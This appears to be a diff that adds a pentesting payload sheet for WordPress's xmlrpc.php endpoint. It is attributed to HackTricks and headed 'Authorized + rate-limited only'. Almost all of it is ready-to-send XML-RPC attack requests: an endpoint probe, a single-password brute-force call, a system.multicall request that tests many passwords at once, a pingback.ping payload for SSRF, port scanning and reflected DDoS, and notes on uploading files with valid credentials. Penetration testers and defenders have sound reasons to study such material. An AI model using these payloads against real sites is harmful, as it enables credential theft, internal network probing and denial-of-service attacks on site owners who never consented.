@@ -1,0 +1,28 @@
+# WordPress XML-RPC (/xmlrpc.php) payloads. Source: HackTricks. Authorized + rate-limited only.
+
+## Is it enabled? list methods
+<methodCall><methodName>system.listMethods</methodName><params></params></methodCall>
+
+## Credential brute (Incorrect username or password in a 200 = invalid)
+<methodCall><methodName>wp.getUsersBlogs</methodName>
+<params><param><value>admin</value></param><param><value>PASSWORD</value></param></params></methodCall>
+
+## Fast brute — many guesses in ONE request (system.multicall)
+<methodCall><methodName>system.multicall</methodName><params><param><value><array><data>
+  <value><struct>
+    <member><name>methodName</name><value>wp.getUsersBlogs</value></member>
+    <member><name>params</name><value><array><data>
+      <value><array><data><value>admin</value><value>pass1</value></data></array></value>
+      <value><array><data><value>admin</value><value>pass2</value></data></array></value>
+    </data></array></value></member>
+  </struct></value>
+</data></array></value></param></params></methodCall>
+
+## pingback.ping -> SSRF / port-scan / reflected DDoS (faultCode deltas hint open ports)
+<methodCall><methodName>pingback.ping</methodName><params>
+  <param><value><string>http://<OAST-or-internal>:<port>/</string></value></param>
+  <param><value><string>http://<VALID-BLOG-POST-ON-TARGET>/</string></value></param>
+</params></methodCall>
+
+## wp.uploadFile (needs valid creds + capability) — returns the uploaded path
+# methodName wp.uploadFile ; params: blogid, user, pass, struct{name,type,bits(base64)}
